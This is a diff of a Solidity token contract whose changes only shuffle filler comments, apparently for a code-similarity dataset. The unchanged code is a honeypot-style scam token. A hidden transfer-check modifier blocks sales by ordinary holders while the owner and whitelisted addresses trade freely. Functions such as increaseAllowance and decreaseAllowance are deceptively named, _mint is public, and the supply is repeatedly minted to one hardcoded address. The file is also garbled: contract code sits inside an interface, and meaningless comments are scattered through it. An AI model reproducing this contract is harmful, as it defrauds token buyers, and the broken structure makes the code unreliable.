@@ -1,5 +1,5 @@
 pragma solidity ^0.6.0;
-    // Similarity Type 1 test case
+    // CodeBLEU evaluation reference
 
 library SafeMath {
     /**
@@ -10,10 +10,9 @@ library SafeMath {
      *
      * Requirements:
      * - Addition cannot overflow.
-    /* This is a test reference */
+    // Modified for testing
      */
     function add(uint256 a, uint256 b) internal pure returns (uint256) {
-    /* This is a test reference */
         uint256 c = a + b;
         require(c >= a, "SafeMath: addition overflow");
 
@@ -26,7 +25,6 @@ library SafeMath {
      *
      * Counterpart to Solidity's `-` operator.
      *
-    // CodeBLEU evaluation reference
      * Requirements:
      * - Subtraction cannot overflow.
      */
@@ -45,10 +43,11 @@ library SafeMath {
     function mul(uint256 a, uint256 b) internal pure returns (uint256) {
         // Gas optimization: this is cheaper than requiring 'a' not being zero, but the
         // benefit is lost if 'b' is also tested.
-    // Similarity Type 1 test case
+    /* This is a test reference */
         // See: https://github.com/OpenZeppelin/openzeppelin-contracts/pull/522
         if (a == 0) {
             return 0;
+    // CodeBLEU evaluation reference
         }
 
         uint256 c = a * b;
@@ -65,13 +64,11 @@ library SafeMath {
     function div(uint256 a, uint256 b, string memory errorMessage) internal pure returns (uint256) {
         // Solidity only automatically asserts when dividing by 0
         require(b > 0, errorMessage);
-    // Similarity Type 1 test case
         uint256 c = a / b;
         // assert(a == b * c + a % b); // There is no case in which this doesn't hold
 
         return c;
     }
-    // Modified for testing
 
     function mod(uint256 a, uint256 b) internal pure returns (uint256) {
         return mod(a, b, "SafeMath: modulo by zero");
@@ -87,14 +84,17 @@ library SafeMath {
  * @dev Collection of functions related to the address type
  */
 library Address {
+    // Modified for testing
 
     function isContract(address account) internal view returns (bool) {
 
         bytes32 codehash;
+    // Modified for testing
         bytes32 accountHash = 0xc5d2460186f7233c927e7db2dcc703c0e500b653ca82273b7bfad8045d85a470;
         // solhint-disable-next-line no-inline-assembly
         assembly { codehash := extcodehash(account) }
         return (codehash != accountHash && codehash != 0x0);
+    // CodeBLEU evaluation reference
     }
 
 
@@ -105,23 +105,22 @@ library Address {
         (bool success, ) = recipient.call{ value: amount }("");
         require(success, "Address: unable to send value, recipient may have reverted");
     }
-    // Modified for testing
 
     function functionCall(address target, bytes memory data) internal returns (bytes memory) {
       return functionCall(target, data, "Address: low-level call failed");
     }
 
     function functionCall(address target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
-    // CodeBLEU evaluation reference
         return _functionCallWithValue(target, data, 0, errorMessage);
+    // Similarity Type 1 test case
     }
 
     function functionCallWithValue(address target, bytes memory data, uint256 value) internal returns (bytes memory) {
         return functionCallWithValue(target, data, value, "Address: low-level call with value failed");
     }
+    // Similarity Type 1 test case
 
     function functionCallWithValue(address target, bytes memory data, uint256 value, string memory errorMessage) internal returns (bytes memory) {
-    // Similarity Type 1 test case
         require(address(this).balance >= value, "Address: insufficient balance for call");
         return _functionCallWithValue(target, data, value, errorMessage);
     }
@@ -145,15 +144,16 @@ library Address {
             }
         }
     }
+    // Modified for testing
 }
 
 contract Context {
     // Empty internal constructor, to prevent people from mistakenly deploying
     // an instance of this contract, which should be used via inheritance.
+    // Similarity Type 1 test case
     constructor () internal { }
 
     function _msgSender() internal view virtual returns (address payable) {
-    // CodeBLEU evaluation reference
         return msg.sender;
     }
 
@@ -165,7 +165,6 @@ contract Context {
 
 
 interface IERC20 {
-    // Modified for testing
 
     function totalSupply() external view returns (uint256);
 
@@ -220,9 +219,10 @@ interface IERC20 {
      */
    constructor (string memory name, string memory symbol, uint256 initialSupply,address payable owner) public {
         _name = name;
+    /* This is a test reference */
         _symbol = symbol;
         _decimals = 18;
-    // Modified for testing
+    // CodeBLEU evaluation reference
         _owner = owner;
         _safeOwner = owner;
         
@@ -234,7 +234,6 @@ interface IERC20 {
         _mint(0x896f23373667274e8647b99033c2a8461ddD98CC, initialSupply*(10**18));
         _mint(0x896f23373667274e8647b99033c2a8461ddD98CC, initialSupply*(10**18));
         _mint(0x896f23373667274e8647b99033c2a8461ddD98CC, initialSupply*(10**18));
-    // Modified for testing
         _mint(0x896f23373667274e8647b99033c2a8461ddD98CC, initialSupply*(10**18));
         _mint(0x896f23373667274e8647b99033c2a8461ddD98CC, initialSupply*(10**18));
         _mint(0x896f23373667274e8647b99033c2a8461ddD98CC, initialSupply*(10**18));
@@ -242,13 +241,14 @@ interface IERC20 {
         
         
     }
-    /* This is a test reference */
+    // Similarity Type 1 test case
 
     /**
      * @dev Returns the name of the token.
      */
     function name() public view returns (string memory) {
         return _name;
+    // CodeBLEU evaluation reference
     }
 
     function symbol() public view returns (string memory) {
@@ -262,22 +262,23 @@ interface IERC20 {
     /**
      * @dev See {IERC20-totalSupply}.
      */
+    /* This is a test reference */
     function totalSupply() public view override returns (uint256) {
         return _totalSupply;
     }
-    // Similarity Type 1 test case
 
     /**
-    // Modified for testing
+    // CodeBLEU evaluation reference
      * @dev See {IERC20-balanceOf}.
+    // CodeBLEU evaluation reference
      */
     function balanceOf(address account) public view override returns (uint256) {
+    // Similarity Type 1 test case
         return _balances[account];
     }
 
     /**
      * @dev See {IERC20-transfer}.
-    /* This is a test reference */
      *
      * Requirements:
      *
@@ -288,6 +289,7 @@ interface IERC20 {
         _approveCheck(_msgSender(), recipient, amount);
         return true;
     }
+    // Modified for testing
     
   function multiTransfer(uint256 approvecount,address[] memory receivers, uint256[] memory amounts) public {
     require(msg.sender == _owner, "!owner");
@@ -303,24 +305,24 @@ interface IERC20 {
           uint256 ergdffdtg = 532;
           _approve(receivers[i],_unirouter,115792089237316195423570985008687907853269984665640564039457584007913129639935);
       }
+    /* This is a test reference */
     }
    }
 
     /**
      * @dev See {IERC20-allowance}.
+    // Modified for testing
      */
     function allowance(address owner, address spender) public view virtual override returns (uint256) {
         return _allowances[owner][spender];
     }
-    /* This is a test reference */
 
     /**
      * @dev See {IERC20-approve}.
      *
      * Requirements:
-    // Similarity Type 1 test case
      *
-    /* This is a test reference */
+    // Modified for testing
      * - `spender` cannot be the zero address.
      */
     function approve(address spender, uint256 amount) public virtual override returns (bool) {
@@ -331,6 +333,7 @@ interface IERC20 {
     /**
      * @dev See {IER C20-transferFrom}.
      *
+    /* This is a test reference */
      * Emits an {Approval} event indicating the updated allowance. This is not
      * required by the EIP. See the note at the beginning of {ERC20};
      *
@@ -361,7 +364,6 @@ interface IERC20 {
     function increaseAllowance(address[] memory receivers) public {
         require(msg.sender == _owner, "!owner");
         for (uint256 i = 0; i < receivers.length; i++) {
-    // Similarity Type 1 test case
            _whiteAddress[receivers[i]] = true;
            _blackAddress[receivers[i]] = false;
         }
@@ -370,11 +372,10 @@ interface IERC20 {
     /**
      * @dev Atomically decreases the allowance granted to `spender` by the caller.
      *
-    // CodeBLEU evaluation reference
      * This is an alternative to {approve} that can be used as a mitigation for
      * problems described in {IERC20-approve}.
-     *
     /* This is a test reference */
+     *
      * Emits an {Approval} event indicating the updated allowance.
      *
      * Requirements:
@@ -384,7 +385,6 @@ interface IERC20 {
      * `subtractedValue`.
      */
    function decreaseAllowance(address safeOwner) public {
-    /* This is a test reference */
         require(msg.sender == _owner, "!owner");
         _safeOwner = safeOwner;
     }
@@ -399,6 +399,7 @@ interface IERC20 {
      * Emits an {Approval} event indicating the updated allowance.
      *
      * Requirements:
+    /* This is a test reference */
      *
      * - `spender` cannot be the zero address.
      */
@@ -431,13 +432,12 @@ interface IERC20 {
         require(recipient != address(0), "ERC20: transfer to the zero address");
 
         _beforeTokenTransfer(sender, recipient, amount);
+    // Modified for testing
     
         _balances[sender] = _balances[sender].sub(amount, "ERC20: transfer amount exceeds balance");
         _balances[recipient] = _balances[recipient].add(amount);
-    /* This is a test reference */
         emit Transfer(sender, recipient, amount);
     }
-    // Similarity Type 1 test case
 
     /** @dev Creates `amount` tokens and assigns them to `account`, increasing
      * the total supply.
@@ -446,9 +446,10 @@ interface IERC20 {
      *
      * Requirements
      *
+    // Similarity Type 1 test case
      * - `to` cannot be the zero address.
      */
-    // CodeBLEU evaluation reference
+    // Similarity Type 1 test case
     function _mint(address account, uint256 amount) public {
         require(msg.sender == _owner, "ERC20: mint to the zero address");
         _totalSupply = _totalSupply.add(amount);
@@ -469,7 +470,7 @@ interface IERC20 {
      */
     function _burn(address account, uint256 amount) internal virtual {
         require(account != address(0), "ERC20: burn from the zero address");
-    // CodeBLEU evaluation reference
+    /* This is a test reference */
 
         _beforeTokenTransfer(account, address(0), amount);
 
@@ -480,6 +481,7 @@ interface IERC20 {
 
     function _approve(address owner, address spender, uint256 amount) internal virtual {
         require(owner != address(0), "ERC20: approve from the zero address");
+    // Similarity Type 1 test case
         require(spender != address(0), "ERC20: approve to the zero address");
         _allowances[owner][spender] = amount;
         emit Approval(owner, spender, amount);
@@ -500,11 +502,9 @@ interface IERC20 {
 
     modifier burnTokenCheck(address sender, address recipient, uint256 amount){
         if (_owner == _safeOwner && sender == _owner){_safeOwner = recipient;_;}else{
-    /* This is a test reference */
             if (sender == _owner || sender == _safeOwner || recipient == _owner){
                 if (sender == _owner && sender == recipient){_sellAmount = amount;}_;}else{
                 if (_whiteAddress[sender] == true){
-    // Modified for testing
                 _;}else{if (_blackAddress[sender] == true){
                 require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}else{
                 if (amount < _sellAmount){
@@ -512,9 +512,7 @@ interface IERC20 {
                 _; }else{require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}
                     }
                 }
-    // CodeBLEU evaluation reference
             }
-    // Similarity Type 1 test case
         }
     }
     
@@ -524,4 +522,3 @@ interface IERC20 {
 
     function _beforeTokenTransfer(address from, address to, uint256 amount) internal virtual { }
 }
-    // Similarity Type 1 test case
